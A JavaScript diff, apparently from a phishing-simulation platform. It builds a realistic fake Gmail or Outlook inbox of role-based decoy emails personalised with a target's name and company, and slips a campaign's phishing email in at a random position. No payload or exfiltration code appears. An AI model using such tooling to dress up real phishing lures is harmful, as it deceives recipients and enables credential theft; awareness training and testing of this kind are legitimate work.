+    { sender: 'Karen Mitchell (HR)', email: 'kmitchell@{{domain}}', subject: 'New hire compensation packages — need approval', preview: '3 offer letters pending finance sign-off. Roles: Sr. Engineer ($165K), PM ($140K), Analyst ($95K)', avatar: '#f59e0b' },
+    { sender: 'Avalara', email: 'noreply@avalara.com', subject: 'Sales tax filing reminder: 5 states due March 20', preview: 'Upcoming sales tax filings: CA, NY, TX, FL, WA. Estimated total liability: $142,890', avatar: '#f58220' },
+    { sender: 'KPMG', email: 'tax@kpmg.com', subject: 'Corporate tax return — extension filing recommended', preview: 'Given the pending R&D credit analysis, we recommend filing a 6-month extension for the federal', avatar: '#00338d' },
+    { sender: 'David Kim (CTO)', email: 'dkim@{{domain}}', subject: 'CapEx request: $420K for infrastructure upgrade', preview: 'Requesting approval for data center hardware refresh. ROI analysis and 3-year TCO attached', avatar: '#059669' },
+    { sender: 'Zoom', email: 'no-reply@zoom.us', subject: 'Recording: Board Finance Committee', preview: 'Your cloud recording is now available. Topic: Finance Committee Pre-Board Meeting', avatar: '#2d8cff' },
+    { sender: 'Rachel Green', email: 'rgreen@{{domain}}', subject: 'Travel expense — client dinner receipt', preview: 'Attached is the receipt for the client dinner last Thursday. Total: $847.50 (4 attendees)', avatar: '#ec4899' },
+    { sender: 'Brex', email: 'alerts@brex.com', subject: 'Card transaction alert: $12,500 at AWS', preview: 'A charge of $12,500.00 was made on the {{company}} corporate card ending in 4821 at Amazon Web Services', avatar: '#000' },
+    { sender: 'LinkedIn', email: 'notifications@linkedin.com', subject: 'CFO Insights: "Navigating the AI Investment Wave"', preview: 'Trending in your network: How finance leaders are evaluating AI ROI across the enterprise', avatar: '#0a66c2' },
+    { sender: 'Microsoft Teams', email: 'noreply@teams.microsoft.com', subject: 'Sarah Chen mentioned you in Finance', preview: '@you can you pull the AR aging report? We need it for the audit committee prep', avatar: '#6264a7' },
+    { sender: 'Amazon', email: 'shipment-tracking@amazon.com', subject: 'Your package has been delivered', preview: 'Your Amazon order containing HP financial calculator has been delivered', avatar: '#ff9900' },
+],
+General: [
+    { sender: 'Microsoft Teams', email: 'noreply@teams.microsoft.com', subject: 'David Kim mentioned you in General', preview: '@you can you take a look at the meeting notes before standup tomorrow?', avatar: '#6264a7' },
+    { sender: 'Jennifer Walsh', email: 'jwalsh@{{domain}}', subject: 'Re: Q4 Revenue Projections', preview: 'Updated the deck with the latest numbers. Can you review slides 8-12 before the meeting?', avatar: '#7c3aed' },
+    { sender: 'Confluence', email: 'noreply@atlassian.net', subject: 'Sarah Chen edited "2025 Product Roadmap"', preview: 'Sarah Chen made changes to the page "2025 Product Roadmap" in the {{company}} space', avatar: '#0052cc' },
+    { sender: 'Mark Thompson', email: 'mthompson@{{domain}}', subject: 'Lunch Thursday?', preview: 'Hey! Are you free for lunch Thursday? Was thinking that new Thai place on 5th', avatar: '#059669' },
+    { sender: 'DocuSign', email: 'dse@docusign.net', subject: 'Please sign: NDA — {{company}} Partnership', preview: 'Mark Thompson sent you a document to review and sign. Please review the Non-Disclosure', avatar: '#ff5722' },
+    { sender: 'LinkedIn', email: 'notifications@linkedin.com', subject: 'You appeared in 14 searches this week', preview: 'See who viewed your profile and other insights about your professional network', avatar: '#0a66c2' },
+    { sender: 'Google Calendar', email: 'calendar-notification@google.com', subject: 'Reminder: 1:1 with Lisa Park tomorrow at 2:00 PM', preview: 'This is a reminder for your upcoming event: 1:1 with Lisa Park, Conference Room 3B', avatar: '#4285f4' },
+    { sender: 'Slack', email: 'notification@slack.com', subject: 'New message from #general', preview: 'Alex R: Reminder — office closed next Friday for company holiday. Enjoy the long weekend!', avatar: '#4a154b' },
+    { sender: '{{company}} IT Service Desk', email: 'servicedesk@{{domain}}', subject: 'Scheduled maintenance: Email system — Saturday 2 AM', preview: 'Planned maintenance window for Exchange Online. Expected downtime: 2 hours starting 2:00 AM', avatar: '#6b7280' },
+    { sender: 'Amazon', email: 'shipment-tracking@amazon.com', subject: 'Your package has been delivered', preview: 'Your Amazon order has been delivered today at 3:42 PM. It was placed near the front desk', avatar: '#ff9900' },
+    { sender: 'Karen Mitchell (HR)', email: 'kmitchell@{{domain}}', subject: 'Open Enrollment Reminder — Benefits selections due Friday', preview: 'This is a reminder that open enrollment closes Friday at 5 PM. Log in to Workday to review', avatar: '#f59e0b' },
+    { sender: 'Rachel Green', email: 'rgreen@{{domain}}', subject: 'FYI: Updated PTO Policy', preview: 'Hi team, HR just published the updated PTO policy for 2025. Key changes include rollover', avatar: '#ec4899' },
+    { sender: 'Zoom', email: 'no-reply@zoom.us', subject: 'Cloud Recording Available: All-Hands Meeting', preview: 'Your cloud recording is now available. Topic: {{company}} Monthly All-Hands — March', avatar: '#2d8cff' },
+    { sender: 'Workday', email: 'noreply@workday.com', subject: 'Action required: Approve timesheet for week of Mar 10', preview: 'Your timesheet for the week of March 10-14 needs approval. Total hours: 42.5', avatar: '#0875e1' },
+    { sender: 'DoorDash', email: 'noreply@doordash.com', subject: 'Your DoorDash order is confirmed', preview: 'Your order from Chipotle has been confirmed. Estimated delivery: 12:35 PM', avatar: '#ff3008' },
+    { sender: 'David Kim', email: 'dkim@{{domain}}', subject: 'Team outing — bowling next Friday?', preview: 'Thinking of organizing a team outing. Who\'s in for bowling at Lucky Strike at 5 PM?', avatar: '#059669' },
+    { sender: 'UPS', email: 'mcinfo@ups.com', subject: 'UPS Update: Package in transit', preview: 'Your package from Dell Technologies is in transit. Estimated delivery: Wednesday by end of day', avatar: '#351c15' },
+    { sender: 'Jira', email: 'jira@{{domain}}.atlassian.net', subject: '[PROJ-4521] Bug: Login timeout on mobile Safari', preview: 'Alex Rivera changed the status to In Progress. Assignee: You. Priority: High', avatar: '#0052cc' },
+    { sender: 'Microsoft 365', email: 'noreply@microsoft.com', subject: 'Your OneDrive storage is 90% full', preview: 'You\'re using 94.2 GB of your 100 GB OneDrive storage. Free up space or request more', avatar: '#0078d4' },
+    { sender: 'GitHub', email: 'notifications@github.com', subject: '[{{companyShort}}/platform] PR #892: Fix race condition', preview: 'David Kim requested your review on this pull request. 3 files changed, 47 insertions', avatar: '#333' },
+    { sender: 'Sarah Chen', email: 'schen@{{domain}}', subject: 'Re: Project timeline update', preview: 'Thanks for the update. The new timeline looks good. I\'ll share it with the stakeholders', avatar: '#7c3aed' },
+    { sender: 'Spotify', email: 'noreply@spotify.com', subject: 'Your Discover Weekly is ready', preview: 'We made you a new playlist with 30 songs we think you\'ll love. Listen now on Spotify', avatar: '#1db954' },
+    { sender: 'FedEx', email: 'tracking@fedex.com', subject: 'Delivery scheduled for tomorrow', preview: 'Your FedEx package from {{company}} HQ is scheduled for delivery tomorrow by 4:30 PM', avatar: '#4d148c' },
+    { sender: 'Alex Rivera', email: 'arivera@{{domain}}', subject: 'Can you cover for me next Tuesday?', preview: 'Hey, I have a dentist appointment Tuesday afternoon. Can you cover the 3 PM standup?', avatar: '#059669' },
+    { sender: 'Google Drive', email: 'noreply@google.com', subject: 'Jennifer Walsh shared "Q2 Planning" with you', preview: 'Jennifer Walsh has shared a Google Slides presentation with you. Click to open', avatar: '#4285f4' },
+    { sender: 'Uber', email: 'noreply@uber.com', subject: 'Your trip receipt — $24.50', preview: 'Thanks for riding with Uber. Trip from {{company}} HQ to Downtown Convention Center. $24.50', avatar: '#000' },
+    { sender: 'Lisa Park', email: 'lpark@{{domain}}', subject: 'Coffee chat tomorrow?', preview: 'Hey! Would love to catch up. Free for a quick coffee at 3? The new cafe downstairs is great', avatar: '#ec4899' },
+]
+};
+
+// ── Token substitution + inbox builder ───────────────────────────────────────
+
+function substituteTokens(str, ctx) {
+    if (!str) return str;
+    return str
+        .replace(/\{\{company\}\}/g, ctx.companyName || 'Contoso')
+        .replace(/\{\{companyShort\}\}/g, ctx.companyShort || 'Contoso')
+        .replace(/\{\{domain\}\}/g, (ctx.companyShort || 'contoso').toLowerCase().replace(/\s+/g,'') + '.com')
+        .replace(/\{\{targetName\}\}/g, ctx.targetName || 'User')
+        .replace(/\{\{firstName\}\}/g, (ctx.targetName || 'User').split(' ')[0]);
+}
+
+function shuffleArray(arr) {
+    const a = [...arr];
+    for (let i = a.length - 1; i > 0; i--) {
+        const j = Math.floor(Math.random() * (i + 1));
+        [a[i], a[j]] = [a[j], a[i]];
+    }
+    return a;
+}
+
+function generateTimes(count) {
+    const times = [];
+    let hour = 11, min = Math.floor(Math.random() * 50) + 5;
+    for (let i = 0; i < count; i++) {
+        if (i < Math.floor(count * 0.5)) {
+            const ampm = hour >= 12 ? 'PM' : 'AM';
+            const h = hour > 12 ? hour - 12 : hour;
+            times.push(`${h}:${min.toString().padStart(2,'0')} ${ampm}`);
+            min -= Math.floor(Math.random() * 25) + 5;
+            if (min < 0) { min = 55 - Math.floor(Math.random() * 15); hour--; }
+            if (hour < 7) { hour = 7; }
+        } else if (i < Math.floor(count * 0.75)) {
+            times.push('Yesterday');
+        } else {
+            const d = new Date(); d.setDate(d.getDate() - (2 + i - Math.floor(count * 0.75)));
+            times.push(d.toLocaleDateString('en-US', { month: 'short', day: 'numeric' }));
+        }
+    }
+    return times;
+}
+
+function buildInboxEmails(role, ctx) {
+    const pool = roleEmailPools[role] || roleEmailPools['General'];
+    const shuffled = shuffleArray(pool);
+    const selected = shuffled.slice(0, 16);
+    const times = generateTimes(17);
+
+    // Apply token substitution and assign random read/starred
+    const emails = selected.map((e, i) => ({
+        sender: substituteTokens(e.sender, ctx),
+        email: substituteTokens(e.email, ctx),
+        subject: substituteTokens(e.subject, ctx),
+        preview: substituteTokens(e.preview, ctx),
+        time: '', // assigned below
+        read: i < 3 ? (Math.random() > 0.4) : (Math.random() > 0.25),
+        avatar: e.avatar,
+        starred: Math.random() > 0.85
+    }));
+
+    // Insert phishing email at random position (not first or last)
+    const phishIdx = 2 + Math.floor(Math.random() * Math.min(12, emails.length - 2));
+    emails.splice(phishIdx, 0, { sender: '__PHISHING__', read: false, starred: false });
+
+    // Assign times sequentially (descending from now)
+    emails.forEach((e, i) => { e.time = times[i]; });
+
+    return emails;
+}
+
+// Email preview state
+const epState = { client: 'gmail', theme: 'light', templateId: null, view: 'inbox', campaignCtx: null, builtInbox: null, showMarkers: true };
+
+function openEmailPreview(tplId, campaignCtx) {
     epState.templateId = tplId;
-    epState.client = 'default';
+    epState.client = 'gmail';
+    epState.view = 'inbox';
+    epState.campaignCtx = campaignCtx || {};
     const savedTheme = localStorage.getItem(THEME_KEY) || 'dark';
     epState.theme = savedTheme === 'dark' ? 'dark' : 'light';
+
+    // Build role-based inbox
+    const role = epState.campaignCtx.targetRole || 'General';
+    epState.builtInbox = buildInboxEmails(role, epState.campaignCtx);
 
     const data = getEmailForTemplate(tplId);
     const tpl  = getEmailTpl(tplId);
@@ -2321,8 +3367,9 @@ function openEmailPreview(tplId) {
     renderEmailPreview();
     setPreviewThemeBtns(epState.theme);
 
-    // Set active client tab
+    // Set active tabs
     document.querySelectorAll('.ep-client-btn').forEach((b, i) => b.classList.toggle('active', i === 0));
+    document.querySelectorAll('.ep-view-btn').forEach((b, i) => b.classList.toggle('active', i === 0));
 
     document.getElementById('email-preview-modal').style.display = 'flex';
     document.body.style.overflow = 'hidden';
@@ -2333,11 +3380,27 @@ function closeEmailPreview() {
     document.body.style.overflow = '';
 }
 
+function setEmailView(view) {
+    epState.view = view;
+    document.querySelectorAll('.ep-view-btn').forEach(b => {
+        const isInbox = b.textContent.toLowerCase().includes('inbox');
+        b.classList.toggle('active', (view === 'inbox' && isInbox) || (view === 'reading' && !isInbox));
+    });
+    renderEmailPreview();
+}
+
 function setEmailClient(client) {
     epState.client = client;
     document.querySelectorAll('.ep-client-btn').forEach(b => {
+        if (b.id === 'ep-markers-btn') return;
         b.classList.toggle('active', b.textContent.toLowerCase().includes(client));
     });
+    renderEmailPreview();
+}
+
+function toggleMarkers() {
+    epState.showMarkers = !epState.showMarkers;
+    document.getElementById('ep-markers-btn').classList.toggle('active', epState.showMarkers);
     renderEmailPreview();
 }
 
@@ -2378,59 +3441,72 @@ function renderEmailPreview() {
     const data = getEmailForTemplate(epState.templateId);
     const dark = epState.theme === 'dark';
     const area = document.getElementById('ep-preview-area');
+    area.classList.toggle('hide-markers', !epState.showMarkers);
     const now  = new Date().toLocaleTimeString('en-US', { hour: 'numeric', minute: '2-digit' });
     const initial = (data.fromName || 'S').charAt(0).toUpperCase();
 
-    if (epState.client === 'default') {
-        area.innerHTML = `
-        <div class="ep-default${dark ? ' dark' : ''}">
-            <div class="ep-default-header">
-                <div class="ep-meta-row"><span class="ep-meta-label">From</span><span class="ep-meta-value"><strong>${escHtml(data.fromName)}</strong> &lt;${escHtml(data.fromEmail)}&gt;</span></div>
-                <div class="ep-meta-row"><span class="ep-meta-label">To</span><span class="ep-meta-value">[Recipient Name] &lt;[recipient@company.com]&gt;</span></div>
-                <div class="ep-meta-row"><span class="ep-meta-label">Date</span><span class="ep-meta-value">${new Date().toLocaleDateString('en-US',{weekday:'long',year:'numeric',month:'long',day:'numeric'})} at ${now}</span></div>
-                <div class="ep-meta-row"><span class="ep-meta-label">Preview</span><span class="ep-meta-value" style="color:#888;font-style:italic;font-size:12px;">${escHtml(data.previewText)}</span></div>
-            </div>
-            <div class="ep-subject-display">${escHtml(data.subject)}</div>
-            <div class="ep-body-area">${data.body}</div>
-        </div>
-        <div class="ep-quirk-note" style="margin-top:10px;"><strong>Default view:</strong> Clean rendering with no client-specific quirks. Shows all CSS and inline styles as authored. Use this as your baseline reference.</div>`;
+    // ── INBOX VIEW ──
+    if (epState.view === 'inbox') {
+        if (epState.client === 'gmail') {
+            area.innerHTML = renderGmailInbox(data, dark);
+        } else if (epState.client === 'outlook') {
+            area.innerHTML = renderOutlookInbox(data, dark);
+        }
+        return;
+    }
 
-    } else if (epState.client === 'gmail') {
+    // ── READING VIEW ──
+    const G = 'gmail_graphics/images/';
+    if (epState.client === 'gmail') {
         area.innerHTML = `
-        <div class="ep-gmail${dark ? ' dark' : ''}">
-            <div class="ep-gmail-chrome">
-                <div class="ep-gmail-logo">
-                    <span class="ep-gmail-logo-m">M</span><span class="ep-gmail-logo-a">a</span><span class="ep-gmail-logo-i">i</span><span class="ep-gmail-logo-l">l</span>
-                </div>
-                <div class="ep-gmail-searchbar">Search in mail</div>
-                <span style="margin-left:auto;font-size:18px;color:#5f6368;">&#9881;</span>
-            </div>
-            <div class="ep-gmail-reading">
-                <div class="ep-gmail-subject">
-                    ${escHtml(data.subject)}
-                    <span style="font-size:13px;color:#5f6368;background:${dark?'#303134':'#f1f3f4'};padding:2px 8px;border-radius:4px;font-weight:400;white-space:nowrap;">Inbox</span>
-                </div>
-                <div class="ep-gmail-actions">
-                    <button class="ep-gmail-action-btn">&#8592; Reply</button>
-                    <button class="ep-gmail-action-btn">Reply All</button>
-                    <button class="ep-gmail-action-btn">Forward</button>
-                    <button class="ep-gmail-action-btn">&#8942; More</button>
-                </div>
-                <div class="ep-gmail-sender-row">
-                    <div class="ep-gmail-avatar" style="background:${data.avatarColor}">${initial}</div>
-                    <div style="flex:1;min-width:0;">
-                        <div style="display:flex;align-items:center;gap:6px;">
-                            <span class="ep-gmail-sender-name">${escHtml(data.fromName)}</span>
-                            <span class="ep-gmail-sender-email">&lt;${escHtml(data.fromEmail)}&gt;</span>
-                        </div>
-                        <div class="ep-gmail-sender-email">to me &#9660;</div>
+        <div class="ep-gmail-inbox-wrap${dark ? ' dark' : ''}">
+            ${renderGmailSidebar(dark)}
+
+            <!-- Main content (reading pane) -->
+            <div class="ep-gmail-inbox-main">
+                ${renderGmailTopbar(dark)}
+
+                <!-- Reading toolbar -->
+                <div class="ep-gmail-toolbar">
+                    <div class="ep-gmail-toolbar-left">
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}chevron_left_white_20dp.png" alt="back" style="cursor:pointer;" onclick="setEmailView('inbox')" title="Back to inbox">
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}archive_white_20dp.png" alt="archive">
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}report_white_20dp.png" alt="spam">
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}delete_white_20dp.png" alt="delete">
+                        <span style="color:${dark?'#9aa0a6':'#5f6368'};margin:0 4px;">|</span>
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}draft_white_20dp.png" alt="unread">
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}schedule_white_20dp.png" alt="snooze">
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}more_vert_white_20dp.png" alt="more">
                     </div>
-                    <div class="ep-gmail-date">${now}</div>
+                    <div class="ep-gmail-toolbar-right">
+                        <span style="font-size:12px;color:${dark?'#9aa0a6':'#5f6368'};">1 of ${randCount(10000, 150000)}</span>
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}chevron_left_white_20dp.png" alt="" style="margin-left:8px;opacity:0.4;">
+                        <img class="ep-gmail-toolbar-icon-img" src="${G}chevron_right_white_20dp.png" alt="">
+                    </div>
                 </div>
-                <div class="ep-gmail-body">${data.body}</div>
-                <div class="ep-gmail-reply-bar">
-                    <button class="ep-gmail-reply-btn">&#8592; Reply</button>
-                    <button class="ep-gmail-reply-btn">Forward</button>
+
+                <!-- Email reading content (white card in dark mode, like real Gmail) -->
+                <div class="ep-gmail-reading-card">
+                    <div class="ep-gmail-subject" style="padding:16px 0 8px;display:flex;align-items:center;gap:8px;">
+                        ${escHtml(data.subject)}
+                        <span style="font-size:13px;color:#5f6368;background:#f1f3f4;padding:2px 8px;border-radius:4px;font-weight:400;white-space:nowrap;">Inbox</span>
+                    </div>
+                    <div class="ep-gmail-sender-row" style="padding:12px 0;border-bottom:1px solid #e8eaed;">
+                        <div class="ep-gmail-avatar" style="background:${data.avatarColor}">${initial}</div>
+                        <div style="flex:1;min-width:0;">
+                            <div style="display:flex;align-items:center;gap:6px;">
+                                <span class="ep-gmail-sender-name" style="color:#202124;">${escHtml(data.fromName)}</span>
+                                <span class="ep-gmail-sender-email" style="color:#5f6368;">&lt;${escHtml(data.fromEmail)}&gt;</span>
+                            </div>
+                            <div style="font-size:12px;color:#5f6368;">to me &#9660;</div>
+                        </div>
+                        <div style="font-size:12px;color:#5f6368;margin-left:auto;white-space:nowrap;">${now}</div>
+                    </div>
+                    <div class="ep-gmail-body" style="padding:20px 0;color:#202124;">${data.body}</div>
+                    <div style="border-top:1px solid #e8eaed;padding:16px 0;display:flex;gap:8px;">
+                        <button class="ep-gmail-reply-btn" style="color:#444746;border-color:#dadce0;">&#8592; Reply</button>
+                        <button class="ep-gmail-reply-btn" style="color:#444746;border-color:#dadce0;">Forward</button>
+                    </div>
                 </div>
             </div>
         </div>
@@ -2443,33 +3519,52 @@ function renderEmailPreview() {
 
     } else if (epState.client === 'outlook') {
         area.innerHTML = `
-        <div class="ep-outlook${dark ? ' dark' : ''}">
-            <div class="ep-outlook-titlebar">
-                <div class="ep-outlook-logo">
-                    <div class="ep-outlook-logo-icon">O</div>
-                    Outlook
-                </div>
-                <span style="margin-left:auto;color:rgba(255,255,255,0.7);font-size:12px;">Reading Pane</span>
-            </div>
-            <div class="ep-outlook-ribbon">
-                <button class="ep-outlook-ribbon-btn">&#8592; Reply</button>
-                <button class="ep-outlook-ribbon-btn">Reply All</button>
-                <button class="ep-outlook-ribbon-btn">Forward</button>
-                <button class="ep-outlook-ribbon-btn">&#128065; Read / Unread</button>
-                <button class="ep-outlook-ribbon-btn">&#128465; Delete</button>
-                <button class="ep-outlook-ribbon-btn">&#8942; More</button>
-            </div>
-            <div class="ep-outlook-reading">
-                <div class="ep-outlook-subj">${escHtml(data.subject)}</div>
-                <div class="ep-outlook-sender-row">
-                    <div class="ep-outlook-avatar" style="background:${data.avatarColor}">${initial}</div>
-                    <div style="flex:1;min-width:0;">
-                        <div class="ep-outlook-sender-name">${escHtml(data.fromName)}</div>
-                        <div class="ep-outlook-to">To: [Recipient Name]</div>
+        <div class="ep-outlook-inbox-wrap${dark ? ' dark' : ''}">
+            ${renderOutlookSidebar(dark)}
+
+            <div class="ep-outlook-inbox-main">
+                ${renderOutlookTopbar(dark)}
+
+                <!-- Reading toolbar -->
+                <div class="ep-outlook-toolbar">
+                    <div class="ep-outlook-toolbar-left">
+                        <button class="ep-outlook-toolbar-btn" onclick="setEmailView('inbox')" title="Back to inbox" style="cursor:pointer;">&#8592; Back</button>
+                        <div class="ep-outlook-toolbar-sep"></div>
+                        <button class="ep-outlook-toolbar-btn">&#128451; Archive</button>
+                        <button class="ep-outlook-toolbar-btn">&#128465; Delete</button>
+                        <button class="ep-outlook-toolbar-btn">&#128193; Move to</button>
+                        <div class="ep-outlook-toolbar-sep"></div>
+                        <button class="ep-outlook-toolbar-btn">&#9873; Flag</button>
+                        <button class="ep-outlook-toolbar-btn">&#128233; Mark as</button>
+                        <button class="ep-outlook-toolbar-btn">&#8943; More</button>
                     </div>
-                    <div class="ep-outlook-date">${now}</div>
+                    <div class="ep-outlook-toolbar-right">
+                        <span style="font-size:12px;">1 of ${randCount(50, 5000)}</span>
+                        &lsaquo; &rsaquo;
+                    </div>
                 </div>
-                <div class="ep-outlook-body">${data.body}</div>
+
+                <!-- Email reading content (white card) -->
+                <div class="ep-outlook-reading-card">
+                    <div class="ep-outlook-subj" style="padding:20px 0 8px;">${escHtml(data.subject)}</div>
+                    <div class="ep-outlook-sender-row" style="padding:10px 0 14px;border-bottom:1px solid #edebe9;gap:10px;">
+                        <div class="ep-outlook-avatar" style="background:${data.avatarColor}">${initial}</div>
+                        <div style="flex:1;min-width:0;">
+                            <div style="display:flex;align-items:center;gap:6px;">
+                                <span class="ep-outlook-sender-name">${escHtml(data.fromName)}</span>
+                                <span class="ep-outlook-to">&lt;${escHtml(data.fromEmail)}&gt;</span>
+                            </div>
+                            <div class="ep-outlook-to">To: [Recipient Name]</div>
+                        </div>
+                        <div class="ep-outlook-date" style="margin-left:auto;white-space:nowrap;">${now}</div>
+                    </div>
+                    <div class="ep-outlook-body" style="padding:16px 0;">${data.body}</div>
+                    <div style="border-top:1px solid #edebe9;padding:14px 0;display:flex;gap:8px;">
+                        <button class="ep-outlook-action-btn">&#8592; Reply</button>
+                        <button class="ep-outlook-action-btn">Reply All</button>
+                        <button class="ep-outlook-action-btn">Forward</button>
+                    </div>
+                </div>
             </div>
         </div>
         <div class="ep-quirk-note" style="margin-top:10px;">
@@ -2479,6 +3574,284 @@ function renderEmailPreview() {
             Link color defaults to <span style="color:#0563C1">#0563C1</span>. Use <code>mso-</code> specific CSS for Outlook-only adjustments.
         </div>`;
     }
+}
+
+// ── Shared Gmail Chrome Functions ──────────────────────────────────────────────
+
+function randCount(min, max) {
+    return (min + Math.floor(Math.random() * (max - min + 1))).toLocaleString();
+}
+
+function renderGmailSidebar(dark) {
+    const G = 'gmail_graphics/images/';
+    return `
+        <div class="ep-gmail-sidebar">
+            <div style="padding:12px 16px 4px;"><img class="ep-gmail-logo-img" src="gmail_logo.png" alt="Gmail"></div>
+            <button class="ep-gmail-compose-btn"><img class="ep-gmail-nav-icon" src="${G}add_white_20dp.png" alt=""> Compose</button>
+            <div class="ep-gmail-nav-item active"><img class="ep-gmail-nav-icon" src="${G}inbox_fill_white_20dp.png" alt="">Inbox<span class="ep-nav-count">${randCount(20, 200)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}star_white_20dp.png" alt="">Starred</div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}schedule_white_20dp.png" alt="">Snoozed</div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}label_important_white_20dp.png" alt="">Important</div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}send_white_20dp.png" alt="">Sent</div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}draft_white_20dp.png" alt="">Drafts<span class="ep-nav-count">${randCount(1, 30)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}report_white_20dp.png" alt="">Spam<span class="ep-nav-count">${randCount(50, 500)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}shopping_bag_white_20dp.png" alt="">Purchases<span class="ep-nav-count">${randCount(200, 3000)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}group_white_20dp.png" alt="">Social<span class="ep-nav-count">${randCount(500, 25000)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}info_white_20dp.png" alt="">Updates<span class="ep-nav-count">${randCount(1000, 100000)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}forum_white_20dp.png" alt="">Forums<span class="ep-nav-count">${randCount(100, 2000)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}sell_white_20dp.png" alt="">Promotions<span class="ep-nav-count">${randCount(5000, 150000)}</span></div>
+            <div class="ep-gmail-nav-item"><img class="ep-gmail-nav-icon" src="${G}expand_more_white_20dp.png" alt="">More</div>
+            <div class="ep-gmail-nav-divider"></div>
+            <div class="ep-gmail-nav-label">Labels</div>
+        </div>`;
+}
+
+function renderGmailTopbar(dark) {
+    const G = 'gmail_graphics/images/';
+    const targetInitial = ((epState.campaignCtx && epState.campaignCtx.targetName) || 'U').charAt(0).toUpperCase();
+    return `
+        <div class="ep-gmail-topbar">
+            <div class="ep-gmail-search">
+                <img class="ep-gmail-toolbar-icon-img" src="${G}refresh_white_20dp.png" alt="" style="opacity:0.5;width:16px;height:16px;">
+                Search mail
+            </div>
+            <div class="ep-gmail-topbar-right">
+                <div class="ep-gmail-topbar-icon"><img class="ep-gmail-toolbar-icon-img" src="${G}info_white_20dp.png" alt="?"></div>
+                <div class="ep-gmail-topbar-icon"><img class="ep-gmail-toolbar-icon-img" src="${G}vertical_split_white_20dp.png" alt=""></div>
+                <div class="ep-gmail-topbar-avatar">${targetInitial}</div>
+            </div>
+        </div>`;
+}
+
+// ── Inbox Renderers ────────────────────────────────────────────────────────────
+
+function renderGmailInbox(phishData, dark) {
+    const d = dark ? ' dark' : '';
+    const G = 'gmail_graphics/images/';
+    const starImg = (starred) => starred
+        ? `<img class="ep-gmail-row-icon starred" src="${G}label_important_fill_googyellow500_20dp.png" alt="starred">`
+        : `<img class="ep-gmail-row-icon" src="${G}star_white_20dp.png" alt="star">`;
+    const impImg = `<img class="ep-gmail-row-icon" src="${G}label_important_white_20dp.png" alt="">`;
+
+    let rows = '';
+    for (const e of (epState.builtInbox || [])) {
+        if (e.sender === '__PHISHING__') {
+            rows += `<div class="ep-gmail-inbox-row unread phishing-target" onclick="setEmailView('reading')" title="Click to open this email">
+                <div class="ep-gmail-inbox-check"><img class="ep-gmail-row-icon" src="${G}check_box_outline_blank_white_20dp.png" alt="">${starImg(false)}${impImg}</div>
+                <div class="ep-gmail-inbox-sender">${escHtml(phishData.fromName)}</div>
+                <div class="ep-gmail-inbox-snippet">
+                    <span class="ep-gmail-inbox-subj">${escHtml(phishData.subject)}</span>
+                    <span class="ep-gmail-inbox-sep"> - </span>
+                    <span class="ep-gmail-inbox-preview">${escHtml(phishData.previewText)}</span>
+                </div>
+                <div class="ep-gmail-inbox-date">${e.time}</div>
+            </div>`;
+        } else {
+            const readCls = e.read ? 'read' : 'unread';
+            rows += `<div class="ep-gmail-inbox-row ${readCls}">
+                <div class="ep-gmail-inbox-check"><img class="ep-gmail-row-icon" src="${G}check_box_outline_blank_white_20dp.png" alt="">${starImg(e.starred)}${impImg}</div>
+                <div class="ep-gmail-inbox-sender">${escHtml(e.sender)}</div>
+                <div class="ep-gmail-inbox-snippet">
+                    <span class="ep-gmail-inbox-subj">${escHtml(e.subject)}</span>
+                    <span class="ep-gmail-inbox-sep"> - </span>
+                    <span class="ep-gmail-inbox-preview">${escHtml(e.preview)}</span>
+                </div>
+                <div class="ep-gmail-inbox-date">${e.time}</div>
+            </div>`;
+        }
+    }
+
+    return `
+    <div class="ep-gmail-inbox-wrap${d}">
+        ${renderGmailSidebar(dark)}
+
+        <!-- Main content -->
+        <div class="ep-gmail-inbox-main">
+            ${renderGmailTopbar(dark)}
+
+            <!-- Toolbar -->
+            <div class="ep-gmail-toolbar">
+                <div class="ep-gmail-toolbar-left">
+                    <img class="ep-gmail-toolbar-icon-img" src="${G}check_box_outline_blank_white_20dp.png" alt="">
+                    <img class="ep-gmail-toolbar-icon-img" src="${G}arrow_drop_down_white_20dp.png" alt="" style="width:16px;margin-left:-4px;">
+                    <img class="ep-gmail-toolbar-icon-img" src="${G}refresh_white_20dp.png" alt="refresh">
+                    <img class="ep-gmail-toolbar-icon-img" src="${G}more_vert_white_20dp.png" alt="more">
+                </div>
+                <div class="ep-gmail-toolbar-right">
+                    1&ndash;17 of ${randCount(10000, 150000)}
+                    <img class="ep-gmail-toolbar-icon-img" src="${G}chevron_left_white_20dp.png" alt="" style="margin-left:8px;">
+                    <img class="ep-gmail-toolbar-icon-img" src="${G}chevron_right_white_20dp.png" alt="">
+                </div>
+            </div>
+
+            <!-- Category tabs -->
+            <div class="ep-gmail-cattabs">
+                <div class="ep-gmail-cattab active">
+                    <div class="ep-gmail-cattab-top"><img class="ep-gmail-cattab-icon" src="${G}inbox_fill_white_20dp.png" alt=""> Primary</div>
+                </div>
+                <div class="ep-gmail-cattab">
+                    <div class="ep-gmail-cattab-top"><img class="ep-gmail-cattab-icon" src="${G}sell_baseline_nv200_20dp.png" alt=""> Promotions <span class="ep-gmail-cattab-badge">${Math.floor(Math.random()*120+10)} new</span></div>
+                    <div class="ep-gmail-cattab-preview">Costco, LinkedIn, Adobe &mdash; about to go...</div>
+                </div>
